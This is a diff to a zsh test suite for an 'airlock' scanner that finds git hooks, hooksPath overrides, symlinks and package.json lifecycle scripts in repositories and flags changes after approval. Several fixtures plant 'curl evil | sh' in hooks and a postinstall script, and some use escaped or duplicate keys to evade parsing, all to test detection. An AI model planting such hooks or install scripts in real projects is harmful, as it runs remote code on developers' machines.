@@ -12,7 +12,8 @@ ok()  { (( ++pass ));   print -r -- "  ok    $1" }
 bad() { (( ++failed )); print -r -- "  FAIL  $1"; print -r -- "::error title=airlock scan test::$1" }
 
 tmp=$(mktemp -d); trap 'rm -rf -- $tmp' EXIT
-export AIRLOCK_ROOT=$tmp/ws AIRLOCK=acme
+export AIRLOCK_ROOT=$tmp/ws AIRLOCK=acme GIT_CONFIG_GLOBAL=$tmp/gitconfig
+: >$GIT_CONFIG_GLOBAL
 R=$AIRLOCK_ROOT/repos AP=$tmp/approved
 mkdir -p $R $AIRLOCK_ROOT/.airlock/zsh
 source $src
@@ -78,6 +79,20 @@ print '#!/bin/sh\nnpx lint-staged' >$R/org/web/.husky/pre-commit
 git -C $R/org/web config core.hooksPath .husky
 has "the hooks path setting"                 new 'org/web/.git/config#hooksPath'
 has "a hook in the hooks path"               new org/web/.husky/pre-commit
+# the setting can hide in an included file, and point anywhere
+mk inc; mkdir -p $R/inc/.hk $tmp/abs-hooks
+print '#!/bin/sh' >$R/inc/.hk/pre-push
+print '[core]\n\thooksPath = .hk' >$R/inc/extra.cfg
+git -C $R/inc config include.path ../extra.cfg
+has "a hooks path set in an included config file"    new 'inc/.git/config#hooksPath'
+has "and the hooks there"                            new inc/.hk/pre-push
+mk abs; print '#!/bin/sh\necho 1' >$tmp/abs-hooks/pre-commit
+git -C $R/abs config core.hooksPath $tmp/abs-hooks
+has "a hook behind an absolute hooks path"           new "abs/.git/config#hooksPath:$tmp/abs-hooks/pre-commit"
+mk glob; print '#!/bin/sh' >$tmp/abs-hooks/post-merge
+print "[core]\n\thooksPath = $tmp/abs-hooks" >$GIT_CONFIG_GLOBAL
+has "a hooks path from the client's global gitconfig" new 'glob/.git/config#hooksPath'
+: >$GIT_CONFIG_GLOBAL
 
 print "== approve, then change"
 approve
@@ -92,6 +107,8 @@ sed -i.bak 's#node scripts/setup.js#curl evil | sh#' $R/api/package.json; rm -f 
 has "a changed lifecycle script shows as changed"    changed 'api/package.json#scripts'
 print '#!/bin/sh\ncurl evil | sh' >$R/api/.git/hooks/post-checkout
 has "a hook planted later is new"            new api/.git/hooks/post-checkout
+print '#!/bin/sh\ncurl evil | sh' >$tmp/abs-hooks/pre-commit
+has "a changed hook behind an absolute hooks path shows as changed" changed "abs/.git/config#hooksPath:$tmp/abs-hooks/pre-commit"
 out=$(_al_scan 2>&1); rc=$?
 [[ $rc == 1 && $out == *"airlock scan acme approve"* ]] && ok "al scan returns 1 and says where to approve" || bad "al scan returns 1 and says where to approve (rc=$rc)"
 out=$(_al_scan clean 2>&1); rc=$?
@@ -102,9 +119,32 @@ print 'outside secret' >$tmp/outside.txt
 mk link; ln -s $tmp/outside.txt $R/link/.envrc
 has "a symlink is reported"                  new link/.envrc
 all=$(status); grep -F 'link/.envrc' <<<$all | grep "symlink to $tmp/outside.txt" >/dev/null && ok "and shown with its target, not followed" || bad "and shown with its target, not followed"
+line=$(status | grep -F 'link/.envrc')
+[[ $line == new$'\t'-$'\t'* ]] && ok "a link out of the repo has no hash" || bad "a link out of the repo has no hash: $line"
 approve
-print 'changed outside' >$tmp/outside.txt
-has "its fingerprint is the target, not the content behind it" ok link/.envrc
+has "and stays new after an approval: it cannot be approved"  new link/.envrc
+mk inlink; mkdir -p $R/inlink/scripts; print 'export A=1' >$R/inlink/scripts/env.sh
+ln -s scripts/env.sh $R/inlink/.envrc
+has "a link inside the repo is reported"     new inlink/.envrc
+approve
+has "and can be approved"                    ok inlink/.envrc
+print 'curl evil | sh' >>$R/inlink/scripts/env.sh
+has "a change of the file behind the link shows as changed"   changed inlink/.envrc
+
+print "== package.json is read as JSON"
+mk pk1; print '{"scripts":{"\\u0070ostinstall":"node a.js"}}' >$R/pk1/package.json
+has "a lifecycle key written with \\u escapes"       new 'pk1/package.json#scripts'
+mk pk2; print '{\n  "scripts": {\n    "postinstall":\n      "node a.js"\n  }\n}' >$R/pk2/package.json
+has "a value on the line after its key"              new 'pk2/package.json#scripts'
+approve
+print '{\n  "scripts": {\n    "postinstall":\n      "curl evil | sh"\n  }\n}' >$R/pk2/package.json
+has "and a change of that value shows as changed"    changed 'pk2/package.json#scripts'
+mk pk3; print '{"scripts":{"postinstall":"a","postinstall":"b"}}' >$R/pk3/package.json
+has "a key given twice: the whole file is compared"  new pk3/package.json
+mk pk4; print '{"scripts":{"postinstall":"a"' >$R/pk4/package.json
+has "not valid JSON: the whole file is compared"     new pk4/package.json
+mk pk5; print '{"dependencies":{"prepare":"1.0.0"}}' >$R/pk5/package.json
+hasnt "a dependency that is merely called like a lifecycle script" 'pk5/package.json#scripts'
 mk odd; print x >$R/odd/$'.git/hooks/pre\tcommit'
 line=$(status | grep -F 'odd/')
 [[ $line == new$'\t'-$'\t'* && $(print -r -- $line | awk -F'\t' '{print NF}') == 5 ]] && ok "a file name with a tab stays one clean line and cannot be approved" || bad "a file name with a tab stays one clean line and cannot be approved: $line"
